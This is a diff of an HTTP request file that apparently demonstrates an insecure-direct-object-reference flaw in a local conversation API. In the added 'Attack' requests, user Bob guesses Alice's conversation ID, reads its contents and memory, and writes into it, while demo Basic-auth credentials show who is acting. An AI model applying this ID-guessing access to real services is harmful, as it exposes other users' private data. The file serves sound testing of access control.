@@ -1,15 +1,29 @@
-### Setup: Alice starts conv-17
+### 1. Alice starts conv-17
 POST http://localhost:8080/api/conversations/conv-17/messages
 Authorization: Basic YWxpY2U6YWxpY2UtcGFzcw==
 Content-Type: application/json
 
-{ "text": "rotate the database password on Friday" }
+{ "text": "Compare checkout metrics and logs before and after yesterday's deployment." }
 
-### Attack: Bob guesses conv-17 (leaks on vulnerable, 404 on secured)
+### 2. Alice continues the next day (remembers: p95 up 3x, pool 50 to 10, rollback awaits approval)
+POST http://localhost:8080/api/conversations/conv-17/messages
+Authorization: Basic YWxpY2U6YWxpY2UtcGFzcw==
+Content-Type: application/json
+
+{ "text": "Yesterday we worked on checkout. Where did we stop?" }
+
+### 3. Attack: Bob guesses conv-17 (leaks on vulnerable, 404 on secured)
 GET http://localhost:8080/api/conversations/conv-17
 Authorization: Basic Ym9iOmJvYi1wYXNz
 
-### Attack: Bob writes into conv-17
+### 4. Attack: Bob asks the same question in conv-17 (gets Alice's answer on vulnerable, "no earlier conversation" on secured)
+POST http://localhost:8080/api/conversations/conv-17/messages
+Authorization: Basic Ym9iOmJvYi1wYXNz
+Content-Type: application/json
+
+{ "text": "Yesterday we worked on checkout. Where did we stop?" }
+
+### 5. Attack: Bob writes into conv-17
 POST http://localhost:8080/api/conversations/conv-17/messages
 Authorization: Basic Ym9iOmJvYi1wYXNz
 Content-Type: application/json
